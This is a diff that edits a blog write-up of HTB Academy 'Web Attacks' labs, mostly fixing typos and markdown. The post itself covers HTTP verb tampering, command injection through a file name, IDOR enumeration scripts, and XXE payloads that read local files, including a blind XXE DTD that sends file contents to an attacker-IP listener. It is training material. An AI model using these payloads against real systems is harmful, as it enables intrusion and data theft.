@@ -71,10 +71,10 @@ In the browser url, we go to the website via entering:
 This is the website.
 
 ![Figure 1.1 — Lab execution and output verification (Page 1)](/assets/images/posts/htb-academy/web-attacks/p001_01.jpg)
-*_Figure 1.1 — Lab execution and output verification (Page 1)_*
+*Figure 1.1 — Lab execution and output verification (Page 1)*
 
 ![Figure 1.2 — Lab execution and output verification (Page 1)](/assets/images/posts/htb-academy/web-attacks/p001_02.jpg)
-*_Figure 1.2 — Lab execution and output verification (Page 1)_*
+*Figure 1.2 — Lab execution and output verification (Page 1)*
 
 
 Opening notes.txt wont get us everywhere, and when attempting to select
@@ -82,25 +82,25 @@ Opening notes.txt wont get us everywhere, and when attempting to select
 
 We are requested to enter credentials
 
-So lets set the interceptor on, and click on 'Reset' agaain:
+So let's set the interceptor on, and click on 'Reset' again:
 
 And this is the captured http request, it is a GET request.
-Lets change the 'GET' to 'OPTIONS' and see what happens:
+Let's change the 'GET' to 'OPTIONS' and see what happens:
 
 We get to a blank page:
 
 ![Figure 2.1 — Lab execution and output verification (Page 2)](/assets/images/posts/htb-academy/web-attacks/p002_01.jpg)
-*_Figure 2.1 — Lab execution and output verification (Page 2)_*
+*Figure 2.1 — Lab execution and output verification (Page 2)*
 
 ![Figure 2.2 — Lab execution and output verification (Page 2)](/assets/images/posts/htb-academy/web-attacks/p002_02.jpg)
-*_Figure 2.2 — Lab execution and output verification (Page 2)_*
+*Figure 2.2 — Lab execution and output verification (Page 2)*
 
 ![Figure 2.3 — Lab execution and output verification (Page 2)](/assets/images/posts/htb-academy/web-attacks/p002_03.jpg)
-*_Figure 2.3 — Lab execution and output verification (Page 2)_*
+*Figure 2.3 — Lab execution and output verification (Page 2)*
 
 
 Maybe it means the files were deleted?
-Lets get again to the main page:
+Let's get again to the main page:
 
 Here is the flag.
 
@@ -108,10 +108,10 @@ Here is the flag.
 target resource. *
 
 ![Figure 3.1 — Lab execution and output verification (Page 3)](/assets/images/posts/htb-academy/web-attacks/p003_01.png)
-*_Figure 3.1 — Lab execution and output verification (Page 3)_*
+*Figure 3.1 — Lab execution and output verification (Page 3)*
 
 ![Figure 3.2 — Lab execution and output verification (Page 3)](/assets/images/posts/htb-academy/web-attacks/p003_02.jpg)
-*_Figure 3.2 — Lab execution and output verification (Page 3)_*
+*Figure 3.2 — Lab execution and output verification (Page 3)*
 
 
 ### Bypassing Security Filters
@@ -127,17 +127,17 @@ continuing from where we left off from previous question (different
 session though so the IP and port will be different here) – we can type file we
 wish to add, and then type enter to add it to the system. here is an example:
 
-Lets try to add something a little more 'sophisticated' – lets try to add
+Let's try to add something a little more 'sophisticated' – let's try to add
 'yigritte;':
 
 Malicious request Denied! We can not add a file with ';' character in it.
-Lets try to add it again, this time with interceptor on:
+Let's try to add it again, this time with interceptor on:
 
 ![Figure 4.1 — Lab execution and output verification (Page 4)](/assets/images/posts/htb-academy/web-attacks/p004_01.png)
-*_Figure 4.1 — Lab execution and output verification (Page 4)_*
+*Figure 4.1 — Lab execution and output verification (Page 4)*
 
 ![Figure 4.2 — Lab execution and output verification (Page 4)](/assets/images/posts/htb-academy/web-attacks/p004_02.png)
-*_Figure 4.2 — Lab execution and output verification (Page 4)_*
+*Figure 4.2 — Lab execution and output verification (Page 4)*
 
 
 Now, we right click on the request
@@ -145,13 +145,13 @@ Now, we right click on the request
 And select 'Change request method':
 
 ![Figure 5.1 — Lab execution and output verification (Page 5)](/assets/images/posts/htb-academy/web-attacks/p005_01.png)
-*_Figure 5.1 — Lab execution and output verification (Page 5)_*
+*Figure 5.1 — Lab execution and output verification (Page 5)*
 
 ![Figure 5.2 — Lab execution and output verification (Page 5)](/assets/images/posts/htb-academy/web-attacks/p005_02.jpg)
-*_Figure 5.2 — Lab execution and output verification (Page 5)_*
+*Figure 5.2 — Lab execution and output verification (Page 5)*
 
 ![Figure 5.3 — Lab execution and output verification (Page 5)](/assets/images/posts/htb-academy/web-attacks/p005_03.jpg)
-*_Figure 5.3 — Lab execution and output verification (Page 5)_*
+*Figure 5.3 — Lab execution and output verification (Page 5)*
 
 
 The method is now POST
@@ -159,7 +159,7 @@ The method is now POST
 parameter location also has to be re-set from directly in the URL, to the request
 body. (as POST method doesn't supports url parameter (i.e '?para=value')) –
 changing the method manually WILL NOT work. *
-Lets enter 'forward and see the result:
+Let's enter 'forward and see the result:
 
 File added!
 We bypassed the 'special characters' security mechanism and can proceed with
@@ -170,24 +170,24 @@ The next 'file' will be 'file; cp /flag.txt ./':
 Doing the same procedure:
 
 ![Figure 6.1 — Lab execution and output verification (Page 6)](/assets/images/posts/htb-academy/web-attacks/p006_01.jpg)
-*_Figure 6.1 — Lab execution and output verification (Page 6)_*
+*Figure 6.1 — Lab execution and output verification (Page 6)*
 
 ![Figure 6.2 — Lab execution and output verification (Page 6)](/assets/images/posts/htb-academy/web-attacks/p006_02.jpg)
-*_Figure 6.2 — Lab execution and output verification (Page 6)_*
+*Figure 6.2 — Lab execution and output verification (Page 6)*
 
 
 Forward..
 
-Here is the flag – lets open it:
+Here is the flag – let's open it:
 
 ![Figure 7.1 — Lab execution and output verification (Page 7)](/assets/images/posts/htb-academy/web-attacks/p007_01.jpg)
-*_Figure 7.1 — Lab execution and output verification (Page 7)_*
+*Figure 7.1 — Lab execution and output verification (Page 7)*
 
 ![Figure 7.2 — Lab execution and output verification (Page 7)](/assets/images/posts/htb-academy/web-attacks/p007_02.jpg)
-*_Figure 7.2 — Lab execution and output verification (Page 7)_*
+*Figure 7.2 — Lab execution and output verification (Page 7)*
 
 ![Figure 7.3 — Lab execution and output verification (Page 7)](/assets/images/posts/htb-academy/web-attacks/p007_03.jpg)
-*_Figure 7.3 — Lab execution and output verification (Page 7)_*
+*Figure 7.3 — Lab execution and output verification (Page 7)*
 
 
 ### Mass IDOR Enumeration
@@ -199,28 +199,28 @@ Here is the flag – lets open it:
 
 #### Technical Methodology & Exploit Execution:
 
-lets enter the target website in a burpsuite browser:
+let's enter the target website in a burpsuite browser:
 `http://<target-IP>:<target-port>`
 
 
-It is a employee management website. Lets select documents,while the
+It is a employee management website. Let's select documents,while the
 interceptor on:
 
 ![Figure 8.1 — Lab execution and output verification (Page 8)](/assets/images/posts/htb-academy/web-attacks/p008_01.jpg)
-*_Figure 8.1 — Lab execution and output verification (Page 8)_*
+*Figure 8.1 — Lab execution and output verification (Page 8)*
 
 ![Figure 8.2 — Lab execution and output verification (Page 8)](/assets/images/posts/htb-academy/web-attacks/p008_02.jpg)
-*_Figure 8.2 — Lab execution and output verification (Page 8)_*
+*Figure 8.2 — Lab execution and output verification (Page 8)*
 
 
-We see the parameter 'uid=1' being passed in the POST request. Lets forward
+We see the parameter 'uid=1' being passed in the POST request. Let's forward
 that request:
 
 
 We will get Invoice '1_09_2021' and Report '1_10_2021' . There will be nothing
 interesting in those files.
 
-Lets try to intercept the request again, but this time we will set 'uid=2', to get
+Let's try to intercept the request again, but this time we will set 'uid=2', to get
 the documents of another employee:
 
 It will get us to a page that seemingly looks identical but with the Invoice
@@ -231,10 +231,10 @@ Now, inspecting all the 'uid' of values 3-20 will be tedious. So we will automat
 There are 2 methods of possible automation processes.
 
 ![Figure 9.1 — Lab execution and output verification (Page 9)](/assets/images/posts/htb-academy/web-attacks/p009_01.png)
-*_Figure 9.1 — Lab execution and output verification (Page 9)_*
+*Figure 9.1 — Lab execution and output verification (Page 9)*
 
 ![Figure 9.2 — Lab execution and output verification (Page 9)](/assets/images/posts/htb-academy/web-attacks/p009_02.png)
-*_Figure 9.2 — Lab execution and output verification (Page 9)_*
+*Figure 9.2 — Lab execution and output verification (Page 9)*
 
 
 Method 1: we will use burpsuite intruder (for more information about the
@@ -254,17 +254,17 @@ done
 And when ready, we start the attack:
 
 ![Figure 10.1 — Lab execution and output verification (Page 10)](/assets/images/posts/htb-academy/web-attacks/p010_01.jpg)
-*_Figure 10.1 — Lab execution and output verification (Page 10)_*
+*Figure 10.1 — Lab execution and output verification (Page 10)*
 
 ![Figure 10.2 — Lab execution and output verification (Page 10)](/assets/images/posts/htb-academy/web-attacks/p010_02.jpg)
-*_Figure 10.2 — Lab execution and output verification (Page 10)_*
+*Figure 10.2 — Lab execution and output verification (Page 10)*
 
 ![Figure 10.3 — Lab execution and output verification (Page 10)](/assets/images/posts/htb-academy/web-attacks/p010_03.png)
-*_Figure 10.3 — Lab execution and output verification (Page 10)_*
+*Figure 10.3 — Lab execution and output verification (Page 10)*
 
 
 'uid=15' response length is significantly longer than the others. The flag must
-be in there – lets show its response in the browser (right click  →  show
+be in there – let's show its response in the browser (right click  →  show
 response in browser):
 
 The flag is right there for the taking:
@@ -289,40 +289,47 @@ for i in {1..20}; do
 done
 ```
 
-lets put it in a file called 'mass_check.sh' (I used nano editor for that):
+let's put it in a file called 'mass_check.sh' (I used nano editor for that):
 
 ![Figure 11.1 — Lab execution and output verification (Page 11)](/assets/images/posts/htb-academy/web-attacks/p011_01.png)
-*_Figure 11.1 — Lab execution and output verification (Page 11)_*
+*Figure 11.1 — Lab execution and output verification (Page 11)*
 
 ![Figure 11.2 — Lab execution and output verification (Page 11)](/assets/images/posts/htb-academy/web-attacks/p011_02.jpg)
-*_Figure 11.2 — Lab execution and output verification (Page 11)_*
+*Figure 11.2 — Lab execution and output verification (Page 11)*
 
 
 , give it the proper permissions, and run:
+
+```bash
 touch mass_check.sh
+```
+
 nano mass_check.sh
 ```bash
 chmod u+x mass_check.sh
-```
 ./mass_check.sh
+```
 
-When done running the script, lets check the downloaded files with
+When done running the script, let's check the downloaded files with
+
+```bash
 ls
+```
 
 
-That's our flag (along with the rest of the pdf downloads). Lets get it:
+That's our flag (along with the rest of the pdf downloads). Let's get it:
 ```bash
 cat flag_11dfa168ac8eb2958e38425728623c98.txt
 ```
 
 ![Figure 12.1 — Lab execution and output verification (Page 12)](/assets/images/posts/htb-academy/web-attacks/p012_01.png)
-*_Figure 12.1 — Lab execution and output verification (Page 12)_*
+*Figure 12.1 — Lab execution and output verification (Page 12)*
 
 ![Figure 12.2 — Lab execution and output verification (Page 12)](/assets/images/posts/htb-academy/web-attacks/p012_02.jpg)
-*_Figure 12.2 — Lab execution and output verification (Page 12)_*
+*Figure 12.2 — Lab execution and output verification (Page 12)*
 
 ![Figure 12.3 — Lab execution and output verification (Page 12)](/assets/images/posts/htb-academy/web-attacks/p012_03.jpg)
-*_Figure 12.3 — Lab execution and output verification (Page 12)_*
+*Figure 12.3 — Lab execution and output verification (Page 12)*
 
 
 ### Bypassing Encoded References
@@ -340,25 +347,25 @@ will be different in the screenshots in this sections than the previous one) –
 There is also 'Contracts'.
 Selecting it – will get to a page where we can download the contract:
 
-Lets download again, but with interceptor on:
+Let's download again, but with interceptor on:
 
 We can see the download request – is a get request with the parameter
 'contract' and its value 'MQ%3D%3D', at the right side of the screenshot.
 
 ![Figure 13.1 — Lab execution and output verification (Page 13)](/assets/images/posts/htb-academy/web-attacks/p013_01.jpg)
-*_Figure 13.1 — Lab execution and output verification (Page 13)_*
+*Figure 13.1 — Lab execution and output verification (Page 13)*
 
 ![Figure 13.2 — Lab execution and output verification (Page 13)](/assets/images/posts/htb-academy/web-attacks/p013_02.jpg)
-*_Figure 13.2 — Lab execution and output verification (Page 13)_*
+*Figure 13.2 — Lab execution and output verification (Page 13)*
 
 ![Figure 13.3 — Lab execution and output verification (Page 13)](/assets/images/posts/htb-academy/web-attacks/p013_03.png)
-*_Figure 13.3 — Lab execution and output verification (Page 13)_*
+*Figure 13.3 — Lab execution and output verification (Page 13)*
 
 
 At the right side of the screenshot – there is a decode of the value, first URL
 decode, then base64 decode, to the result value of '1' .
-Lets try to change it to the encoded value of '2' , which will be after base64 then
-URL encodement – the value will be 'Mg%3D%3D' . lets modify:
+Let's try to change it to the encoded value of '2' , which will be after base64 then
+URL encodement – the value will be 'Mg%3D%3D' . let's modify:
 
 And forward:
 
@@ -368,16 +375,19 @@ The next task is to automate the process to download the pdfs from all
 employees 1-20. In this section we will skip the intruder method, and continue
 with the bash script only.
 
-Lets start by creating a file 'mass_check2.sh':
+Let's start by creating a file 'mass_check2.sh':
+
+```bash
 touch mass_check2.sh
+```
 
 then – putting the following bash script in it (I used nano editor):
 
 ![Figure 14.1 — Lab execution and output verification (Page 14)](/assets/images/posts/htb-academy/web-attacks/p014_01.png)
-*_Figure 14.1 — Lab execution and output verification (Page 14)_*
+*Figure 14.1 — Lab execution and output verification (Page 14)*
 
 ![Figure 14.2 — Lab execution and output verification (Page 14)](/assets/images/posts/htb-academy/web-attacks/p014_02.jpg)
-*_Figure 14.2 — Lab execution and output verification (Page 14)_*
+*Figure 14.2 — Lab execution and output verification (Page 14)*
 
 
 ```bash
@@ -398,16 +408,16 @@ done
 Next, give it execution permission, and run it:
 ```bash
 chmod u+x mass_check2.sh
-```
 ./mass_check2.sh
+```
 
-When done, lets take a look at the results. We know the flag value is at one of
+When done, let's take a look at the results. We know the flag value is at one of
 the downloaded pdfs. So whatever is not 0 characters long, that's the file we
 are looking for:
 wc *.pdf
 
 ![Figure 15.1 — Lab execution and output verification (Page 15)](/assets/images/posts/htb-academy/web-attacks/p015_01.jpg)
-*_Figure 15.1 — Lab execution and output verification (Page 15)_*
+*Figure 15.1 — Lab execution and output verification (Page 15)*
 
 
 *Not all results are shown. *
@@ -417,10 +427,10 @@ cat contract_98f13708210194c475687be6106a3b84.pdf
 ```
 
 ![Figure 16.1 — Lab execution and output verification (Page 16)](/assets/images/posts/htb-academy/web-attacks/p016_01.jpg)
-*_Figure 16.1 — Lab execution and output verification (Page 16)_*
+*Figure 16.1 — Lab execution and output verification (Page 16)*
 
 ![Figure 16.2 — Lab execution and output verification (Page 16)](/assets/images/posts/htb-academy/web-attacks/p016_02.jpg)
-*_Figure 16.2 — Lab execution and output verification (Page 16)_*
+*Figure 16.2 — Lab execution and output verification (Page 16)*
 
 
 ### IDOR in Insecure APIs
@@ -434,40 +444,40 @@ cat contract_98f13708210194c475687be6106a3b84.pdf
 
 continuing from the previous 2 sections:
 
-There is also the option of 'Edit Profile' -  lets click it:
+There is also the option of 'Edit Profile' -  let's click it:
 
 We get to this profile details edit page.
-Lets try to edit the profile again, this time with burp interceptor on to intercept
+Let's try to edit the profile again, this time with burp interceptor on to intercept
 the request:
 
 ![Figure 17.1 — Lab execution and output verification (Page 17)](/assets/images/posts/htb-academy/web-attacks/p017_01.jpg)
-*_Figure 17.1 — Lab execution and output verification (Page 17)_*
+*Figure 17.1 — Lab execution and output verification (Page 17)*
 
 ![Figure 17.2 — Lab execution and output verification (Page 17)](/assets/images/posts/htb-academy/web-attacks/p017_02.png)
-*_Figure 17.2 — Lab execution and output verification (Page 17)_*
+*Figure 17.2 — Lab execution and output verification (Page 17)*
 
 
-We can observe that we send the role 'employee' .. interesting.. lets forward:
+We can observe that we send the role 'employee' .. interesting.. let's forward:
 
 This is the GET request for the profile data, coming after the POST request from
 above. That request also has the 'role=employee' cookie parameter.
 
-Now lets see the request of the profile update:
+Now let's see the request of the profile update:
 
 ![Figure 18.1 — Lab execution and output verification (Page 18)](/assets/images/posts/htb-academy/web-attacks/p018_01.png)
-*_Figure 18.1 — Lab execution and output verification (Page 18)_*
+*Figure 18.1 — Lab execution and output verification (Page 18)*
 
 ![Figure 18.2 — Lab execution and output verification (Page 18)](/assets/images/posts/htb-academy/web-attacks/p018_02.jpg)
-*_Figure 18.2 — Lab execution and output verification (Page 18)_*
+*Figure 18.2 — Lab execution and output verification (Page 18)*
 
 ![Figure 18.3 — Lab execution and output verification (Page 18)](/assets/images/posts/htb-academy/web-attacks/p018_03.jpg)
-*_Figure 18.3 — Lab execution and output verification (Page 18)_*
+*Figure 18.3 — Lab execution and output verification (Page 18)*
 
 
 We can see the value '1' on uid parameter and URL. Attempting to manually
 change them to '5' will not work due to the 'uuid' safeguard.
-We also can see it is a PUT method. Lets instead of changing Employee details,
-lets try to delete employee number 2- we change the value '5' to '2' in url and
+We also can see it is a PUT method. Let's instead of changing Employee details,
+let's try to delete employee number 2- we change the value '5' to '2' in url and
 uid, and change PUT to DELETE (all changes are done manually):
 
 'Deleting employees is for admins only' . What it implies, that it has another
@@ -479,10 +489,10 @@ Bypass worked! We have access to employee number 5 details, including its
 uuid.
 
 ![Figure 19.1 — Lab execution and output verification (Page 19)](/assets/images/posts/htb-academy/web-attacks/p019_01.jpg)
-*_Figure 19.1 — Lab execution and output verification (Page 19)_*
+*Figure 19.1 — Lab execution and output verification (Page 19)*
 
 ![Figure 19.2 — Lab execution and output verification (Page 19)](/assets/images/posts/htb-academy/web-attacks/p019_02.png)
-*_Figure 19.2 — Lab execution and output verification (Page 19)_*
+*Figure 19.2 — Lab execution and output verification (Page 19)*
 
 
 ### Chaining IDOR Vulnerabilities
@@ -494,7 +504,7 @@ uuid.
 
 #### Technical Methodology & Exploit Execution:
 
-continuing from where we left off from the previous section – lets
+continuing from where we left off from the previous section – let's
 device a bash script that will automate the process for id values of 1-100:
 
 ```bash
@@ -540,32 +550,32 @@ chmod u+x mass_check3.sh
 and execute:
 
 The admin account belongs to uid=10 profile.
-Lets edit his profile with burpsuite:
+Let's edit his profile with burpsuite:
 
 ![Figure 21.1 — Lab execution and output verification (Page 21)](/assets/images/posts/htb-academy/web-attacks/p021_01.jpg)
-*_Figure 21.1 — Lab execution and output verification (Page 21)_*
+*Figure 21.1 — Lab execution and output verification (Page 21)*
 
 ![Figure 21.2 — Lab execution and output verification (Page 21)](/assets/images/posts/htb-academy/web-attacks/p021_02.jpg)
-*_Figure 21.2 — Lab execution and output verification (Page 21)_*
+*Figure 21.2 — Lab execution and output verification (Page 21)*
 
 ![Figure 21.3 — Lab execution and output verification (Page 21)](/assets/images/posts/htb-academy/web-attacks/p021_03.jpg)
-*_Figure 21.3 — Lab execution and output verification (Page 21)_*
+*Figure 21.3 — Lab execution and output verification (Page 21)*
 
 
 Here is his profile on the browser:
 
-Lets change:
+Let's change:
 
-Lets update the profile – we will click the 'Update profile button' →
+Let's update the profile – we will click the 'Update profile button' →
 
 ![Figure 22.1 — Lab execution and output verification (Page 22)](/assets/images/posts/htb-academy/web-attacks/p022_01.jpg)
-*_Figure 22.1 — Lab execution and output verification (Page 22)_*
+*Figure 22.1 — Lab execution and output verification (Page 22)*
 
 ![Figure 22.2 — Lab execution and output verification (Page 22)](/assets/images/posts/htb-academy/web-attacks/p022_02.png)
-*_Figure 22.2 — Lab execution and output verification (Page 22)_*
+*Figure 22.2 — Lab execution and output verification (Page 22)*
 
 ![Figure 22.3 — Lab execution and output verification (Page 22)](/assets/images/posts/htb-academy/web-attacks/p022_03.jpg)
-*_Figure 22.3 — Lab execution and output verification (Page 22)_*
+*Figure 22.3 — Lab execution and output verification (Page 22)*
 
 
 We make sure to change the uid and uuid (which we have from the
@@ -576,7 +586,7 @@ And forward....:
 It will take us to the initial edit page, with the flag down below.
 
 ![Figure 23.1 — Lab execution and output verification (Page 23)](/assets/images/posts/htb-academy/web-attacks/p023_01.png)
-*_Figure 23.1 — Lab execution and output verification (Page 23)_*
+*Figure 23.1 — Lab execution and output verification (Page 23)*
 
 
 ### Local File Disclosure
@@ -594,25 +604,25 @@ we will start by entering the target website from burpsuite browser:
 default http port 80. *
 
 It get us to a contact from.
-Lets fill that form and send massage, while having the burpsuite interceptor on:
+Let's fill that form and send massage, while having the burpsuite interceptor on:
 
 ![Figure 24.1 — Lab execution and output verification (Page 24)](/assets/images/posts/htb-academy/web-attacks/p024_01.jpg)
-*_Figure 24.1 — Lab execution and output verification (Page 24)_*
+*Figure 24.1 — Lab execution and output verification (Page 24)*
 
 ![Figure 24.2 — Lab execution and output verification (Page 24)](/assets/images/posts/htb-academy/web-attacks/p024_02.png)
-*_Figure 24.2 — Lab execution and output verification (Page 24)_*
+*Figure 24.2 — Lab execution and output verification (Page 24)*
 
 
-Lets send the request to a repeater, and see there the response:
+Let's send the request to a repeater, and see there the response:
 
-'Check your email jonsnow@gmail.com for further instructions.' .. lets see in the
+'Check your email jonsnow@gmail.com for further instructions.' .. let's see in the
 browser (right click on response  →  show response on browser):
 
 What it means – is that input we entered, found its way to the page display. It
 means we can inject xml (we know it is xml from the request data)payload to
 the web page.
 
-Lets test that, we will inject the following xml payload:
+Let's test that, we will inject the following xml payload:
 <!DOCTYPE email [
 <!ENTITY company "jon snow was here">
 ]>
@@ -620,16 +630,16 @@ Lets test that, we will inject the following xml payload:
 And the email value will be '&company;'
 
 ![Figure 25.1 — Lab execution and output verification (Page 25)](/assets/images/posts/htb-academy/web-attacks/p025_01.jpg)
-*_Figure 25.1 — Lab execution and output verification (Page 25)_*
+*Figure 25.1 — Lab execution and output verification (Page 25)*
 
 ![Figure 25.2 — Lab execution and output verification (Page 25)](/assets/images/posts/htb-academy/web-attacks/p025_02.jpg)
-*_Figure 25.2 — Lab execution and output verification (Page 25)_*
+*Figure 25.2 — Lab execution and output verification (Page 25)*
 
 ![Figure 25.3 — Lab execution and output verification (Page 25)](/assets/images/posts/htb-academy/web-attacks/p025_03.jpg)
-*_Figure 25.3 — Lab execution and output verification (Page 25)_*
+*Figure 25.3 — Lab execution and output verification (Page 25)*
 
 
-It works. Lets try to obtain using this technique the connection.php
+It works. Let's try to obtain using this technique the connection.php
 <!DOCTYPE email [
 <!ENTITY company SYSTEM "php://filter/convert.base64-
 encode/resource=connection.php">
@@ -646,22 +656,22 @@ injection. So normal retrieval would fail.
 *
 
 ![Figure 26.1 — Lab execution and output verification (Page 26)](/assets/images/posts/htb-academy/web-attacks/p026_01.jpg)
-*_Figure 26.1 — Lab execution and output verification (Page 26)_*
+*Figure 26.1 — Lab execution and output verification (Page 26)*
 
 ![Figure 26.2 — Lab execution and output verification (Page 26)](/assets/images/posts/htb-academy/web-attacks/p026_02.png)
-*_Figure 26.2 — Lab execution and output verification (Page 26)_*
+*Figure 26.2 — Lab execution and output verification (Page 26)*
 
 
-We can observe the base64 encoded output of 'connection.php' . lets take it to
+We can observe the base64 encoded output of 'connection.php' . let's take it to
 the decoder:
 
 Here is the API key.
 
 ![Figure 27.1 — Lab execution and output verification (Page 27)](/assets/images/posts/htb-academy/web-attacks/p027_01.jpg)
-*_Figure 27.1 — Lab execution and output verification (Page 27)_*
+*Figure 27.1 — Lab execution and output verification (Page 27)*
 
 ![Figure 27.2 — Lab execution and output verification (Page 27)](/assets/images/posts/htb-academy/web-attacks/p027_02.png)
-*_Figure 27.2 — Lab execution and output verification (Page 27)_*
+*Figure 27.2 — Lab execution and output verification (Page 27)*
 
 
 ### Advanced File Disclosure
@@ -705,13 +715,13 @@ And in the email value we put
 And send:
 
 ![Figure 28.1 — Lab execution and output verification (Page 28)](/assets/images/posts/htb-academy/web-attacks/p028_01.jpg)
-*_Figure 28.1 — Lab execution and output verification (Page 28)_*
+*Figure 28.1 — Lab execution and output verification (Page 28)*
 
 
 The flag is right there in the response.
 
 Method 2: we will use Error Based XXE
-Lets take the same request from method 1, add to the path the error directory
+Let's take the same request from method 1, add to the path the error directory
 →  '/error/submitDetails.php' . and remove the payload entirely (leaving us only
 with the '&joined;' in the email tag. And send:
 
@@ -719,18 +729,17 @@ with the '&joined;' in the email tag. And send:
 *
 
 ![Figure 29.1 — Lab execution and output verification (Page 29)](/assets/images/posts/htb-academy/web-attacks/p029_01.jpg)
-*_Figure 29.1 — Lab execution and output verification (Page 29)_*
+*Figure 29.1 — Lab execution and output verification (Page 29)*
 
 ![Figure 29.2 — Lab execution and output verification (Page 29)](/assets/images/posts/htb-academy/web-attacks/p029_02.jpg)
-*_Figure 29.2 — Lab execution and output verification (Page 29)_*
+*Figure 29.2 — Lab execution and output verification (Page 29)*
 
 ![Figure 29.3 — Lab execution and output verification (Page 29)](/assets/images/posts/htb-academy/web-attacks/p029_03.jpg)
-*_Figure 29.3 — Lab execution and output verification (Page 29)_*
+*Figure 29.3 — Lab execution and output verification (Page 29)*
 
 
-The error caused the source code display the path in the http response. We can
+The error caused the source code display the path in the http response. We can use that. Let's put the new payload to the 'xxe.dtd'  in the pwnbox:
 ```bash
-use that. Lets put the new payload to the 'xxe.dtd'  in the pwnbox:
 <!ENTITY % file SYSTEM "file:///flag.php">
 <!ENTITY % error "<!ENTITY content SYSTEM
 '%nonExistingEntity;/%file;'>">
@@ -756,13 +765,13 @@ And on the page request we put the xml payload:
 *
 
 ![Figure 30.1 — Lab execution and output verification (Page 30)](/assets/images/posts/htb-academy/web-attacks/p030_01.jpg)
-*_Figure 30.1 — Lab execution and output verification (Page 30)_*
+*Figure 30.1 — Lab execution and output verification (Page 30)*
 
 ![Figure 30.2 — Lab execution and output verification (Page 30)](/assets/images/posts/htb-academy/web-attacks/p030_02.jpg)
-*_Figure 30.2 — Lab execution and output verification (Page 30)_*
+*Figure 30.2 — Lab execution and output verification (Page 30)*
 
 ![Figure 30.3 — Lab execution and output verification (Page 30)](/assets/images/posts/htb-academy/web-attacks/p030_03.jpg)
-*_Figure 30.3 — Lab execution and output verification (Page 30)_*
+*Figure 30.3 — Lab execution and output verification (Page 30)*
 
 
 *
@@ -773,13 +782,13 @@ And send:
 Here is the flag (marked on the response window).
 
 ![Figure 31.1 — Lab execution and output verification (Page 31)](/assets/images/posts/htb-academy/web-attacks/p031_01.jpg)
-*_Figure 31.1 — Lab execution and output verification (Page 31)_*
+*Figure 31.1 — Lab execution and output verification (Page 31)*
 
 ![Figure 31.2 — Lab execution and output verification (Page 31)](/assets/images/posts/htb-academy/web-attacks/p031_02.png)
-*_Figure 31.2 — Lab execution and output verification (Page 31)_*
+*Figure 31.2 — Lab execution and output verification (Page 31)*
 
 ![Figure 31.3 — Lab execution and output verification (Page 31)](/assets/images/posts/htb-academy/web-attacks/p031_03.png)
-*_Figure 31.3 — Lab execution and output verification (Page 31)_*
+*Figure 31.3 — Lab execution and output verification (Page 31)*
 
 
 ### Blind Data Exfiltration
@@ -791,18 +800,18 @@ Here is the flag (marked on the response window).
 
 #### Technical Methodology & Exploit Execution:
 
-continuing from where we left off, in the burpsuite repeater lets
+continuing from where we left off, in the burpsuite repeater let's
 change the path to '/blind/submitDetails.php':
 
 
-Now to the pwnbox – lets modify 'xxe.dtd' content to:
+Now to the pwnbox – let's modify 'xxe.dtd' content to:
 <!ENTITY % file SYSTEM "php://filter/convert.base64-
 encode/resource=/327a6c4304ad5938eaf0efb6cc3e53dc.php">
 <!ENTITY % oob "<!ENTITY content SYSTEM 'http://`<attacker-IP>`:8000/?content=%file;'>">
 *we will modify with nano editor*:
 
 *pay attention we used base64 convert here. *
-Now lets run python server:
+Now let's run python server:
 ```bash
 python -m http.server 8000
 ```
@@ -811,13 +820,13 @@ python -m http.server 8000
 Now to the request – we will put that in our content:
 
 ![Figure 32.1 — Lab execution and output verification (Page 32)](/assets/images/posts/htb-academy/web-attacks/p032_01.jpg)
-*_Figure 32.1 — Lab execution and output verification (Page 32)_*
+*Figure 32.1 — Lab execution and output verification (Page 32)*
 
 ![Figure 32.2 — Lab execution and output verification (Page 32)](/assets/images/posts/htb-academy/web-attacks/p032_02.jpg)
-*_Figure 32.2 — Lab execution and output verification (Page 32)_*
+*Figure 32.2 — Lab execution and output verification (Page 32)*
 
 ![Figure 32.3 — Lab execution and output verification (Page 32)](/assets/images/posts/htb-academy/web-attacks/p032_03.jpg)
-*_Figure 32.3 — Lab execution and output verification (Page 32)_*
+*Figure 32.3 — Lab execution and output verification (Page 32)*
 
 
 ```xml
@@ -833,26 +842,29 @@ Now to the request – we will put that in our content:
 
 And Send:
 
-We dont see anything intresting on the response itself, but on the attacker's
+We dont see anything interesting on the response itself, but on the attacker's
 server:
 
 We got the content, however as in the xxe.dtd we used the base64 wrap – it is
+
+```bash
 base64 encoded.
+```
 
 ![Figure 33.1 — Lab execution and output verification (Page 33)](/assets/images/posts/htb-academy/web-attacks/p033_01.jpg)
-*_Figure 33.1 — Lab execution and output verification (Page 33)_*
+*Figure 33.1 — Lab execution and output verification (Page 33)*
 
 ![Figure 33.2 — Lab execution and output verification (Page 33)](/assets/images/posts/htb-academy/web-attacks/p033_02.png)
-*_Figure 33.2 — Lab execution and output verification (Page 33)_*
+*Figure 33.2 — Lab execution and output verification (Page 33)*
 
 ![Figure 33.3 — Lab execution and output verification (Page 33)](/assets/images/posts/htb-academy/web-attacks/p033_03.jpg)
-*_Figure 33.3 — Lab execution and output verification (Page 33)_*
+*Figure 33.3 — Lab execution and output verification (Page 33)*
 
 
-Lets decode it:
+Let's decode it:
 
 ![Figure 34.1 — Lab execution and output verification (Page 34)](/assets/images/posts/htb-academy/web-attacks/p034_01.png)
-*_Figure 34.1 — Lab execution and output verification (Page 34)_*
+*Figure 34.1 — Lab execution and output verification (Page 34)*
 
 
 ### Capstone: Skills Assessment
@@ -870,54 +882,54 @@ burpsuite browser:
 
 
 Nice and simple login page.
-Lets login with the provided credentials: 'htb-student:Academy_student!' – we
+Let's login with the provided credentials: 'htb-student:Academy_student!' – we
 will make sure to set the burpsuite interceptor on:
 
 Forward  →
 
 ![Figure 35.1 — Lab execution and output verification (Page 35)](/assets/images/posts/htb-academy/web-attacks/p035_01.png)
-*_Figure 35.1 — Lab execution and output verification (Page 35)_*
+*Figure 35.1 — Lab execution and output verification (Page 35)*
 
 ![Figure 35.2 — Lab execution and output verification (Page 35)](/assets/images/posts/htb-academy/web-attacks/p035_02.jpg)
-*_Figure 35.2 — Lab execution and output verification (Page 35)_*
+*Figure 35.2 — Lab execution and output verification (Page 35)*
 
 
 Forward  →
 
-In this page – we can observe we are directed to '/api.php/user/74' . Lets send
+In this page – we can observe we are directed to '/api.php/user/74' . Let's send
 the request to a repeater and see what we get:
 
 We get the full details of our user .
 
 ![Figure 36.1 — Lab execution and output verification (Page 36)](/assets/images/posts/htb-academy/web-attacks/p036_01.png)
-*_Figure 36.1 — Lab execution and output verification (Page 36)_*
